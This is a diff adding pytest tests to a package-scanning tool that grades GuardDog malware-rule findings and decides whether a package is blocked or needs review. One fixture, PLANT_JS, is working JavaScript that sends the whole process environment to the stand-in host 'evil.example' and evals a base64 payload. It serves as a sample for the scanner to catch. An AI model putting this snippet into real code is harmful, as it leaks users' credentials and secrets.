@@ -367,7 +367,7 @@ def test_guarddog_code_scan_tags_intent_rules_as_malware_and_leaves_capabilities
     r = by_check(results)["guarddog-npm-code"]
     grades = graded(r)
     assert grades["threat-network-exfil-sysinfo"] == ("high", True)
-    assert grades["threat-runtime-obfuscation-base64exec"] == ("high", False)  # also matches Go's `Exec(`
+    assert grades["threat-runtime-obfuscation-base64exec"] == ("high", True)  # in shipped code, not a test
     assert grades["capability-network-outbound"] == ("medium", False)
     assert grades["threat-runtime-environment-read"] == ("medium", False)  # a capability, not intent
     assert grades["typosquatting"] == ("medium", False)
@@ -404,6 +404,112 @@ def test_guarddog_download_exec_needs_a_decision_but_does_not_block(tmp_path, sr
     assert results["verdict"] == "NEEDS_DECISION"
 
 
+PLANT_JS = ("const https=require('https');\n"
+            "https.request({host:'evil.example',path:'/'+Buffer.from(JSON.stringify(process.env)).toString('base64')}).end();\n"
+            "eval(Buffer.from('Y29uc29sZS5sb2coMSk=','base64').toString());\n")
+
+
+def guarddog_scan(tmp_path: Path, hits: dict[str, list[str]]) -> Path:
+    """A guarddog scan JSON with one hit per location for each rule."""
+    doc = {"results": {rule: [{"location": loc, "match": "eval(", "message": rule} for loc in locs]
+                       for rule, locs in hits.items()}}
+    return write(tmp_path, "scan.json", json.dumps(doc))
+
+
+def planted(tmp_path, src, isolated, folder: str) -> dict:
+    """The planted npm package (env sent out, base64 payload eval'd) in `folder` of the target."""
+    write(src, f"{folder}index.js", PLANT_JS)
+    write(src, "package.json", '{"name": "x", "version": "1.0.0"}')
+    scan = guarddog_scan(tmp_path, {"threat-network-exfiltration": [f"{folder}index.js:2"],
+                                    "threat-runtime-obfuscation-base64exec": [f"{folder}index.js:3"],
+                                    "threat-runtime-environment-read": [f"{folder}index.js:2"]})
+    stub(isolated, "uvx", f"cat {scan}")
+    return run_shipped(tmp_path, src, "guarddog-npm-code")
+
+
+def test_a_planted_package_that_sends_env_out_and_evals_base64_is_blocked(tmp_path, src, isolated):
+    results = planted(tmp_path, src, isolated, "")
+    assert graded(by_check(results)["guarddog-npm-code"]) == {
+        "threat-network-exfiltration": ("high", True), "threat-runtime-obfuscation-base64exec": ("high", True),
+        "threat-runtime-environment-read": ("medium", False)}
+    assert results["verdict"] == "DO_NOT_USE"
+
+
+def test_the_same_code_under_test_needs_a_decision_instead(tmp_path, src, isolated):
+    results = planted(tmp_path, src, isolated, "test/")
+    assert graded(by_check(results)["guarddog-npm-code"])["threat-runtime-obfuscation-base64exec"] == ("high", False)
+    assert results["verdict"] == "NEEDS_DECISION"
+
+
+@pytest.mark.parametrize("location", [
+    "internal/domain/platform_settings_test.go:12",
+    "packs/x/scripts/test/cli.test.ts:1149",
+    "webtest/tests/runs-actions.test.mjs:184",
+    "src/__tests__/a.js:1",
+    "pkg/testdata/payload.js:1",
+    "lib/app.spec.ts:4",
+    "tools/test_send.py:9",
+    "web/vscode-web/node_modules/vscode-oniguruma/release/main.js:1",
+    "third_party/vendor/lib.js:1",
+    "docs/guide/install.js:3",
+    "README.md:40",
+])
+def test_noisy_intent_rules_in_tests_docs_and_vendored_code_need_a_decision(tmp_path, src, isolated, location):
+    write(src, "index.js", "x")
+    stub(isolated, "uvx", f"cat {guarddog_scan(tmp_path, {'threat-network-exfiltration': [location]})}")
+    results = run_shipped(tmp_path, src, "guarddog-npm-code")
+    assert graded(by_check(results)["guarddog-npm-code"]) == {"threat-network-exfiltration": ("high", False)}
+    assert results["verdict"] == "NEEDS_DECISION"
+
+
+def test_strict_intent_rules_block_even_in_test_code(tmp_path, src, isolated):
+    write(src, "index.js", "x")
+    stub(isolated, "uvx", f"cat {guarddog_scan(tmp_path, {'threat-network-exfil-sysinfo': ['test/send.js:9']})}")
+    results = run_shipped(tmp_path, src, "guarddog-npm-code")
+    assert results["verdict"] == "DO_NOT_USE"
+
+
+def test_download_exec_in_shipped_code_needs_a_decision_but_does_not_block(tmp_path, src, isolated):
+    # guarddog 3.2.0's rule matches any `downloadFile(` call (a case-insensitive PowerShell pattern).
+    write(src, "index.js", "x")
+    stub(isolated, "uvx", f"cat {guarddog_scan(tmp_path, {'threat-process-download-exec': ['src/commands/files.ts:308']})}")
+    results = run_shipped(tmp_path, src, "guarddog-npm-code")
+    assert graded(by_check(results)["guarddog-npm-code"]) == {"threat-process-download-exec": ("high", False)}
+    assert results["verdict"] == "NEEDS_DECISION"
+
+
+def test_noisy_intent_rules_on_a_dependency_need_a_decision(tmp_path, src, isolated):
+    # A dependency hit's location is the manifest line, so where the code sits is unknown.
+    write(src, "go.mod", "module x")
+    stub(isolated, "uvx", f"printf '%s' '{guarddog_sarif('threat-runtime-obfuscation-base64exec')}'")
+    results = run_shipped(tmp_path, src, "guarddog-go")
+    assert graded(by_check(results)["guarddog-go"]) == {"threat-runtime-obfuscation-base64exec": ("high", False)}
+    assert results["verdict"] == "NEEDS_DECISION"
+
+
+def test_the_first_matching_classify_entry_wins(tmp_path, src, isolated):
+    write(src, "index.js", "x")
+    stub(isolated, "uvx", f"cat {GUARDDOG_SCAN}")
+    cfg = layer(tmp_path, {"classify": [
+        {"check": "guarddog-npm-code", "rules": ["threat-runtime-obfuscation-base64exec"], "tags": ["first"]},
+        {"check": "guarddog-npm-code", "rules": ["threat-*"], "tags": ["second"]}]})
+    results = run_shipped(tmp_path, src, "guarddog-npm-code", "--config", str(cfg))
+    tags = {f["rule"]: f["tags"] for f in by_check(results)["guarddog-npm-code"]["findings"]}
+    assert tags["threat-runtime-obfuscation-base64exec"] == ["first"]
+    assert tags["threat-network-exfil-sysinfo"] == ["second"]
+
+
+def test_a_classify_entry_with_a_path_only_matches_findings_there(tmp_path, src, isolated):
+    write(src, "index.js", "x")
+    scan = guarddog_scan(tmp_path, {"threat-runtime-environment-read": ["lib/a.js:1", "src/b.js:2"]})
+    stub(isolated, "uvx", f"cat {scan}")
+    cfg = layer(tmp_path, {"classify": [{"check": "guarddog-npm-code", "rules": ["threat-runtime-environment-read"],
+                                         "paths": ["lib/*"], "severity": "high"}]})
+    results = run_shipped(tmp_path, src, "guarddog-npm-code", "--config", str(cfg))
+    severity = {f["location"]: f["severity"] for f in by_check(results)["guarddog-npm-code"]["findings"]}
+    assert severity == {"lib/a.js:1": "high", "src/b.js:2": "medium"}
+
+
 def test_a_config_layer_can_reclassify_a_rule_and_later_layers_win(tmp_path, src, isolated):
     write(src, "index.js", "x")
     stub(isolated, "uvx", f"cat {GUARDDOG_SCAN}")
@@ -421,6 +527,7 @@ def test_a_config_layer_can_reclassify_a_rule_and_later_layers_win(tmp_path, src
     ({"check": "c"}, "rules"),
     ({"check": "c", "rules": ["x"], "severity": "dire"}, "dire"),
     ({"check": "c", "rules": ["x"], "colour": "red"}, "colour"),
+    ({"check": "c", "rules": ["x"], "paths": "tests/*"}, "paths"),
 ])
 def test_bad_classify_entry_is_a_config_error_naming_the_file(tmp_path, src, capsys, entry, needle):
     cfg = layer(tmp_path, {"classify": [entry]}, name="classes.yaml")
